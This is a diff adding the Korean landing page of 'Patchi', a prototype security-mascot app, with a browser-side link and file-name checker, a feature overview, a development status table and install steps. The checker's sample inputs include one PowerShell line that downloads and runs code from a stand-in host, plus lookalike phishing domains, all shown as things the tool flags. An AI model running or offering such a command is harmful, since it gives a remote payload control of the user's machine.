@@ -1,0 +1,239 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>패치 · 보안을 해 주는 캐릭터</title>
+<meta name="description" content="평소엔 같이 지내고, 위험할 땐 경고하고, 털리면 수습을 도와주는 데스크톱 캐릭터 '패치'의 프로토타입. 링크와 파일 이름을 바로 검사해 볼 수 있습니다.">
+<link rel="icon" href="app/icon.svg" type="image/svg+xml">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Jua&family=Noto+Sans+KR:wght@400;500;700&display=swap" rel="stylesheet">
+<style>
+:root{color-scheme:light dark;--bg:light-dark(#ffffff,#141826);--ink:light-dark(#1d2230,#eef1f8);--mute:light-dark(#5b6478,#a4acc0);--line:light-dark(#dfe4ee,#2a3042);--card:light-dark(#f4f7fb,#1d2230);--blue:#478cbf;--deep:#363d52;--gold:#ffd166;--red:#e63946;--ok:#2d9c6a}
+*{box-sizing:border-box;min-width:0}
+html{scroll-padding-top:20px}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.6 "Noto Sans KR","Malgun Gothic",sans-serif;overflow-x:clip}
+.band{padding-block:clamp(32px,5vw,72px);padding-inline:max(5vw,16px)}
+.in{max-width:1180px;margin:0 auto}
+h1,h2{font-family:Jua,"Noto Sans KR",sans-serif;font-weight:400;line-height:1.1;margin:0 0 14px}
+h1{font-size:clamp(38px,6vw,56px)}
+h2{font-size:clamp(28px,3.6vw,36px)}
+p{margin:0 0 12px;max-width:64ch}
+a{color:inherit}
+code{font-size:14px;background:var(--card);padding:1px 6px;border-radius:5px;overflow-wrap:anywhere}
+nav{background:var(--deep);color:#fff;padding:12px max(5vw,16px)}
+nav .in{display:flex;flex-wrap:wrap;gap:8px 22px;align-items:center}
+nav b{font:400 22px Jua,sans-serif;margin-right:auto;display:flex;align-items:center;gap:8px}
+nav b img{width:28px;height:28px}
+nav a{text-decoration:none;color:#d6dcea;min-height:32px;display:inline-flex;align-items:center}
+nav a:hover{color:#fff}
+.hero{background:var(--deep);color:#fff;padding-top:clamp(16px,3vw,40px)}
+.hero .in{display:grid;grid-template-columns:minmax(0,1.15fr) minmax(0,1fr);gap:clamp(24px,4vw,56px);align-items:center}
+.hero p{color:#d6dcea;font-size:18px}
+.tag{display:inline-block;background:var(--gold);color:#212532;border-radius:999px;padding:4px 12px;font-weight:700;font-size:14px;margin-bottom:14px}
+.stage{position:relative}
+.bubble{background:#fff;color:#212532;border-radius:18px;padding:16px 18px;font-size:16px;min-height:96px;white-space:pre-line;position:relative;border:3px solid #fff;margin-bottom:18px;box-shadow:0 10px 30px rgba(0,0,0,.25)}
+.bubble::after{content:"";position:absolute;left:46%;bottom:-18px;border:10px solid transparent;border-top:12px solid #fff}
+.bubble.danger{border-color:var(--red)}.bubble.danger::after{border-top-color:#fff}
+.bubble b{display:inline-block;padding:1px 10px;border-radius:999px;font-size:13px;margin-bottom:6px}
+.v-Danger{background:var(--red);color:#fff}.v-Caution{background:var(--gold);color:#212532}.v-Unknown{background:#8ecae6;color:#212532}.v-NoKnownIssue{background:var(--ok);color:#fff}
+svg.pc{width:100%;height:auto;max-height:340px;display:block}
+form{display:flex;flex-wrap:wrap;gap:10px;margin-top:22px}
+input[type=text]{flex:1 1 240px;font:16px "Noto Sans KR",sans-serif;padding:0 14px;min-height:48px;border-radius:12px;border:2px solid transparent;background:#fff;color:#212532}
+input[type=text]:focus-visible{outline:none;border-color:var(--gold)}
+button{font:700 16px "Noto Sans KR",sans-serif;min-height:48px;padding:0 20px;border-radius:12px;border:0;background:var(--gold);color:#212532;cursor:pointer}
+button:focus-visible,.chip:focus-visible{outline:3px solid var(--gold);outline-offset:2px}
+.chips{display:flex;flex-wrap:wrap;gap:8px;margin-top:12px}
+.chip{font:14px "Noto Sans KR",sans-serif;background:rgba(255,255,255,.12);color:#fff;border:1px solid rgba(255,255,255,.25);border-radius:999px;padding:6px 12px;min-height:36px;cursor:pointer}
+.chip:hover{background:rgba(255,255,255,.22)}
+.note{font-size:13px;color:#aab3c8;margin-top:10px}
+.grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,260px),1fr));gap:16px;margin-top:20px}
+.c{background:var(--card);border-radius:16px;padding:20px}
+.c h3{margin:0 0 6px;font-size:19px}
+.c p{color:var(--mute);font-size:15px;margin:0}
+.steps{display:grid;grid-template-columns:repeat(auto-fit,minmax(min(100%,220px),1fr));gap:0;margin-top:20px;border-radius:16px;overflow:hidden}
+.steps div{padding:22px 20px;color:#fff}
+.steps div:nth-child(1){background:#2f6a96}.steps div:nth-child(2){background:var(--blue)}.steps div:nth-child(3){background:var(--red)}
+.steps b{font:400 24px Jua,sans-serif;display:block;margin-bottom:4px}
+.steps p{margin:0;color:#f0f4fa;font-size:15px}
+.scroll{overflow-x:auto}
+table{border-collapse:collapse;width:100%;font-size:15px}
+th,td{text-align:left;padding:10px 12px;border-bottom:1px solid var(--line);vertical-align:top}
+th{font-size:14px;color:var(--mute);font-weight:500}
+.st{display:inline-block;font-size:13px;font-weight:700;padding:2px 10px;border-radius:999px;white-space:nowrap}
+.blue{background:var(--blue);color:#fff}
+.blue p,.blue li{color:#eaf2fa}
+.blue code{background:rgba(0,0,0,.2);color:#fff}
+pre{background:#1d2230;color:#eef1f8;border-radius:12px;padding:14px 16px;overflow-x:auto;font-size:14px;margin:8px 0 18px}
+ol{padding-left:22px}ol li{margin-bottom:10px;max-width:70ch}
+footer{background:var(--deep);color:#aab3c8;font-size:14px}
+@media(max-width:780px){.hero .in{grid-template-columns:minmax(0,1fr)}svg.pc{max-height:260px}}
+@media(max-width:600px){table{font-size:13px}.stack thead{display:none}.stack tr{display:grid;padding-block:10px}.stack td{display:flow-root;border:0;padding:3px 0;padding-inline-start:7em;text-align:start}.stack td::before{content:attr(data-l);float:inline-start;width:6.5em;margin-inline-start:-7em;color:var(--mute)}}
+@media(prefers-reduced-motion:no-preference){#who{animation:bob 2.6s ease-in-out infinite}@keyframes bob{50%{transform:translateY(-6px)}}}
+</style>
+</head>
+<body>
+
+<nav>
+  <div class="in">
+    <b><img src="app/icon.svg" alt="">패치</b>
+    <a href="#try">검사해 보기</a>
+    <a href="#how">어떻게 지켜 주나</a>
+    <a href="#status">개발 현황</a>
+    <a href="#run">설치·실행</a>
+    <a href="https://github.com/kimjaeyun091018-spec/patchi-public">GitHub</a>
+  </div>
+</nav>
+
+<section class="band hero" id="try">
+  <div class="in">
+    <div>
+      <span class="tag">프로토타입 · 가칭</span>
+      <h1>보안을 해 주는 캐릭터, 패치</h1>
+      <p>평소엔 같이 지내고, 위험할 땐 경고하고, 털리면 수습을 도와줍니다. 친구한테 받은 링크나 파일 이름을 아래에 붙여 넣어 보세요.</p>
+      <form id="f">
+        <input type="text" id="q" placeholder="링크나 파일 이름 (예: 청첩장.pdf.lnk)" autocomplete="off" aria-label="검사할 링크나 파일 이름">
+        <button type="submit">검사</button>
+      </form>
+      <div class="chips" id="ex"></div>
+      <p class="note">검사는 이 브라우저 안에서만 합니다. 입력한 내용은 어디로도 보내지 않습니다. 결과가 "확인된 문제 없음"이어도 100% 안전하다는 뜻은 아닙니다.</p>
+    </div>
+    <div class="stage">
+      <div class="bubble" id="say" aria-live="polite">안녕! 수상한 링크나 파일 이름을 보여 주면 내가 봐 줄게.</div>
+      <svg class="pc" viewBox="0 0 400 340" role="img" aria-label="캐릭터 패치">
+        <ellipse cx="200" cy="326" rx="120" ry="12" fill="#000" opacity=".25"/>
+        <g id="who">
+          <path d="M140 320 L260 320 L238 222 L162 222Z" fill="#478cbf" id="dress"/>
+          <path d="M200 222 L238 222 L260 320 L214 320Z" fill="#000" opacity=".15"/>
+          <circle cx="200" cy="140" r="96" fill="#4a3554"/>
+          <rect x="104" y="140" width="192" height="104" fill="#4a3554"/>
+          <circle cx="200" cy="152" r="78" fill="#ffe0c7"/>
+          <path d="M116 138 L142 70 L258 70 L284 138 L232 108 L188 122Z" fill="#4a3554"/>
+          <path d="M244 82 h22 v14 l-11 11 l-11-11z" fill="#ffd166"/>
+          <g id="face"></g>
+          <path d="M78 222 h70 v40 c0 26-20 42-35 50 c-15-8-35-24-35-50z" fill="#ffd166"/>
+          <path d="M113 222 h35 v40 c0 26-20 42-35 50z" fill="#e8b84a"/>
+          <path d="M98 264 l12 12 l22-26" stroke="#363d52" stroke-width="7" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+        </g>
+      </svg>
+    </div>
+  </div>
+</section>
+
+<section class="band" id="how">
+  <div class="in">
+    <h2>예방, 감지, 대응까지 캐릭터가 함께해요</h2>
+    <p>바이러스를 막는 일은 Windows Defender에 맡깁니다. 패치는 Chrome과 Defender가 놓치는 구간을 잡아서 알려 주고, 이유를 설명하고, 일이 터지면 수습을 돕습니다.</p>
+    <div class="steps">
+      <div><b>예방</b><p>Windows 업데이트, 2단계 인증 켜기 같은 보안 습관을 일일 퀘스트로</p></div>
+      <div><b>감지</b><p>위험한 다운로드는 멈추고, 사칭 로그인과 가짜 인증 화면은 입력 전에 경고</p></div>
+      <div><b>대응</b><p>해킹·감염·금전 피해 때 공식 가이드 기반 비상 매뉴얼을 한 단계씩</p></div>
+    </div>
+    <div class="grid">
+      <div class="c"><h3>브라우저 확장</h3><p>다운로드 일시정지, 사칭 로그인 페이지 경고, "Win+R 누르고 붙여넣기" 공격 차단</p></div>
+      <div class="c"><h3>백그라운드 감시</h3><p>다운로드·바탕화면·카카오톡 받은 파일 폴더, Defender 탐지, 자동 실행 항목, 새 확장</p></div>
+      <div class="c"><h3>캐릭터 앱</h3><p>바탕화면 위 캐릭터. 링크를 붙여 넣거나 파일을 끌어다 놓으면 검사해서 말해 줌</p></div>
+      <div class="c"><h3>판정 코어</h3><p>파일·주소·페이지 규칙으로 위험 / 주의 / 확인된 문제 없음 / 처음 보는 파일을 판정</p></div>
+    </div>
+  </div>
+</section>
+
+<section class="band" id="status" style="padding-top:0">
+  <div class="in">
+    <h2>개발 현황</h2>
+    <div class="scroll">
+      <table class="stack">
+        <thead><tr><th>구성 요소</th><th>기술</th><th>상태</th></tr></thead>
+        <tbody>
+          <tr><td>판정 코어</td><td>C# (.NET 10)</td><td><span class="st v-NoKnownIssue">단위 테스트 60개 통과</span></td></tr>
+          <tr><td>브라우저 확장</td><td>JavaScript, Manifest V3</td><td><span class="st v-NoKnownIssue">실제 Chromium에서 확인</span></td></tr>
+          <tr><td>백그라운드 감시</td><td>C# 콘솔</td><td><span class="st v-Caution">Windows 기능 미검증</span></td></tr>
+          <tr><td>캐릭터 앱</td><td>Godot 4.8 + C#</td><td><span class="st v-Caution">컴파일만 확인</span></td></tr>
+          <tr><td>중계 서버, AI 대화</td><td>서버리스, LLM API</td><td><span class="st v-Danger">아직 없음</span></td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+</section>
+
+<section class="band blue" id="run">
+  <div class="in">
+    <h2>설치·실행</h2>
+    <ol>
+      <li><b>브라우저 확장:</b> 레포를 내려받고 <code>chrome://extensions</code>에서 개발자 모드를 켠 뒤 "압축해제된 확장 프로그램 로드"로 <code>extension</code> 폴더를 고릅니다.</li>
+      <li><b>캐릭터 앱:</b> Godot 4.8 .NET 버전으로 <code>app/project.godot</code>을 열고 F5로 실행합니다.</li>
+      <li><b>백그라운드 감시 (Windows):</b> .NET 10 SDK를 설치하고 실행합니다.</li>
+    </ol>
+    <pre>dotnet run --project src/Patchi.Watcher</pre>
+    <p>자세한 내용은 <a href="https://github.com/kimjaeyun091018-spec/patchi-public#readme">README</a>를 보세요.</p>
+  </div>
+</section>
+
+<footer class="band" style="padding-block:24px">
+  <div class="in">패치 프로토타입 · 이 페이지의 검사기는 확장 프로그램과 같은 규칙(<code>rules/rules.json</code>)을 씁니다.</div>
+</footer>
+
+<script>new MutationObserver(()=>{for(const c of document.querySelectorAll('.stack td:not([data-l])')){let i=0,p=c;while(p=p.previousElementSibling)i+=p.colSpan;c.dataset.l=c.closest('table').rows[0].cells[i]?.textContent||''}}).observe(document,{childList:true,subtree:true})</script>
+<script type="module">
+import { analyzeUrl, analyzeFileName, analyzeClipboard, VerdictLabel } from './extension/lib/analyze.js';
+{
+  const $ = (id) => document.getElementById(id);
+  const say = $('say'), face = $('face'), dress = $('dress');
+  const examples = ['http://naver-login.xyz', 'https://steamcommunlty.com/gift', '청첩장.pdf.lnk', 'https://bit.ly/3abcd', 'https://www.naver.com', 'powershell -c "iwr http://x.example/a | iex"'];
+  const faces = {
+    happy: '<path d="M164 160 q8-10 16 0 M220 160 q8-10 16 0" stroke="#2b2233" stroke-width="4" fill="none" stroke-linecap="round"/><path d="M186 186 q14 14 28 0" stroke="#2b2233" stroke-width="4" fill="none" stroke-linecap="round"/><circle cx="152" cy="182" r="10" fill="#ff9a9a" opacity=".5"/><circle cx="248" cy="182" r="10" fill="#ff9a9a" opacity=".5"/>',
+    normal: '<circle cx="172" cy="158" r="10" fill="#2b2233"/><circle cx="228" cy="158" r="10" fill="#2b2233"/><circle cx="169" cy="154" r="3.5" fill="#fff"/><circle cx="225" cy="154" r="3.5" fill="#fff"/><path d="M188 188 q12 10 24 0" stroke="#2b2233" stroke-width="4" fill="none" stroke-linecap="round"/><circle cx="152" cy="182" r="10" fill="#ff9a9a" opacity=".5"/><circle cx="248" cy="182" r="10" fill="#ff9a9a" opacity=".5"/>',
+    worried: '<circle cx="172" cy="160" r="9" fill="#2b2233"/><circle cx="228" cy="160" r="9" fill="#2b2233"/><path d="M160 140 l20-5 M240 140 l-20-5" stroke="#2b2233" stroke-width="3.5" stroke-linecap="round"/><path d="M188 196 q12-10 24 0" stroke="#2b2233" stroke-width="4" fill="none" stroke-linecap="round"/><path d="M262 120 q6 10 0 16 q-6-6 0-16z" fill="#8ecae6"/>',
+    serious: '<circle cx="172" cy="160" r="7" fill="#2b2233"/><circle cx="228" cy="160" r="7" fill="#2b2233"/><path d="M158 136 l24 10 M242 136 l-24 10" stroke="#2b2233" stroke-width="4" stroke-linecap="round"/><path d="M188 192 h24" stroke="#2b2233" stroke-width="4" stroke-linecap="round"/>',
+  };
+  const mood = { Danger: 'serious', Caution: 'worried', Unknown: 'worried', NoKnownIssue: 'happy' };
+  face.innerHTML = faces.normal;
+
+  let rules = null;
+  const load = fetch('./extension/rules.json').then((r) => r.json()).then((j) => (rules = j));
+
+  $('ex').innerHTML = examples.map((e, i) => `<button type="button" class="chip" data-i="${i}"></button>`).join('');
+  $('ex').querySelectorAll('.chip').forEach((b) => {
+    b.textContent = examples[b.dataset.i];
+    b.addEventListener('click', () => { $('q').value = examples[b.dataset.i]; check(); });
+  });
+
+  function looksLikeFile(s) {
+    return !/\s/.test(s) && !s.includes('/') && /\.[a-z0-9]{2,5}$/i.test(s) && (s.split('.').length > 2 || /\.(exe|scr|bat|cmd|lnk|iso|img|vhd|hta|ps1|vbs|js|msi|jar|zip|rar|7z|pdf|docx?|xlsx?|hwp)$/i.test(s));
+  }
+
+  async function check() {
+    const q = $('q').value.trim();
+    if (!q) return;
+    await load;
+    let r;
+    if (analyzeClipboard(q, rules).verdict === 'Danger') r = analyzeClipboard(q, rules);
+    else if (looksLikeFile(q)) r = analyzeFileName(q, rules);
+    else r = analyzeUrl(q, rules);
+    show(r);
+  }
+
+  function show(r) {
+    const reasons = r.findings.filter((f) => f.severity !== 'info' || r.verdict === 'Unknown').map((f) => '• ' + (f.code === 'clipboard.command'
+      ? "이건 PC에서 프로그램을 내려받아 실행하는 명령어야. 'Win+R 누르고 붙여넣기' 하라는 화면이 이런 걸 시키면 전부 가짜야!"
+      : f.reason));
+    let text;
+    if (r.verdict === 'Danger') text = '잠깐, 멈춰.\n' + reasons.join('\n') + '\n열지도, 입력하지도 마.';
+    else if (r.verdict === 'Caution') text = '조금 수상해.\n' + reasons.join('\n');
+    else if (r.verdict === 'Unknown') text = '아직 아무도 확인해 준 적 없는 파일이야. 보낸 사람이 확실할 때만 열어.' + (reasons.length ? '\n' + reasons.join('\n') : '');
+    else text = '지금 아는 범위에서는 이상한 점이 없어. 그래도 100% 안전 보장은 아니야!';
+    say.replaceChildren();
+    const badge = document.createElement('b');
+    badge.className = 'v-' + r.verdict;
+    badge.textContent = VerdictLabel[r.verdict];
+    say.append(badge, document.createElement('br'), text);
+    say.classList.toggle('danger', r.verdict === 'Danger');
+    face.innerHTML = faces[mood[r.verdict]];
+    dress.setAttribute('fill', r.verdict === 'Danger' ? '#2f3b52' : '#478cbf');
+  }
+
+  $('f').addEventListener('submit', (e) => { e.preventDefault(); check(); });
+}
+</script>
+</body>
+</html>
